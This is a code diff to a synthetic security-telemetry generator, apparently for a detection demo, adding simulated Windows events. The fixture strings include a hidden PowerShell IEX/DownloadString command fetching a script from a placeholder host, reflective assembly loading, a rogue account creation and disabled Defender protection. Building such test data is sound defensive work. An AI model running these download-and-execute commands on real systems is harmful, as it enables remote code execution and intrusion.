@@ -40,6 +40,15 @@ def generate():
     for i in range(4):
         emit(13 + i, 'net_connection', 'network', src_ip='10.10.0.15', dst_ip='203.0.113.20', dst_port=443)
     emit(20, 'outbound_transfer', 'network', dst_ip='203.0.113.55', dst_port=443, bytes_out=6_000_000)
+    # Telemetría avanzada de Windows por PowerShell (v0.6):
+    emit(21, 'process_start', 'windows', process='C:\\Windows\\System32\\cmd.exe', user='analista',
+         details={'pid': 4321, 'cmdline': "powershell -nop -w hidden IEX(New-Object Net.WebClient).DownloadString('http://demo.invalid/a.ps1')"})
+    emit(21.5, 'powershell_script', 'windows', process='powershell.exe', user='analista',
+         details={'ps_event': 4104, 'texto': "IEX (New-Object Net.WebClient).DownloadString('http://demo.invalid/x'); [Reflection.Assembly]::Load($b)"})
+    emit(22, 'account_change', 'windows', user='soporte_tmp',
+         details={'ev': 4720, 'accion': 'usuario_creado'})
+    emit(23, 'defense_status', 'windows',
+         details={'desactivado': True, 'que': 'antivirus en tiempo real (Microsoft Defender)', 'antivirus': False, 'firewall': True})
     # Eventos legítimos para demostrar que no todo se etiqueta como amenaza.
     for i in range(12):
         emit(24+i, 'auth_success', 'windows', user=f'usuario{i%3}', src_ip='192.0.2.20')
